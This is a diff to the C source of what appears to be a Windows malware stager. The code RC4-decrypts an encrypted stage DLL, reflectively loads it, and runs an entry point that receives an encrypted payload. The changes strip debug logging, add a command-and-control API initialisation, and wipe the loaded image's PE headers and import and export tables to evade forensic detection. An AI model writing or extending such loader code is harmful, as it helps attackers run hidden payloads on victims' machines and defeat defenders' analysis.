@@ -1,19 +1,17 @@
 #include "bootstrap.h"
 
 #include <windows.h>
+#include <winsock2.h>
 
-#include <stdio.h>
 #include <stdlib.h>
 
+#include "api.h"
 #include "reflect.h"
 #include "stage_abi.h"
 #include "util/rc4.h"
+#include "winapi.h"
 
-#ifdef DEBUG
-#define BOOTSTRAP_LOG(...) fprintf(stderr, __VA_ARGS__)
-#else
 #define BOOTSTRAP_LOG(...) ((void)0)
-#endif
 
 int staged_loader_bootstrap(const unsigned char *enc_stage,
                             size_t enc_stage_len,
@@ -27,6 +25,8 @@ int staged_loader_bootstrap(const unsigned char *enc_stage,
   void *base;
   staged_loader_main_fn stage_main;
 
+  if (c2_win_api_init() != 0 || wl_winapi_init() != 0)
+    return -1;
   if (rc4_decrypt_alloc(enc_stage, enc_stage_len, stage_key, stage_key_len,
                         &stage, &stage_len) != 0) {
     BOOTSTRAP_LOG("stager: cannot decrypt stage DLL\n");
@@ -46,6 +46,10 @@ int staged_loader_bootstrap(const unsigned char *enc_stage,
     BOOTSTRAP_LOG("stager: stage does not export %s\n", STAGED_LOADER_ENTRY);
     return -1;
   }
+
+  /* The entry point is resolved; the mapped image no longer needs its PE
+   * headers, import names, or export directory. */
+  reflect_wipe_metadata(base);
 
   return stage_main(argc, argv, enc_payload, enc_payload_len, key, key_len);
 }
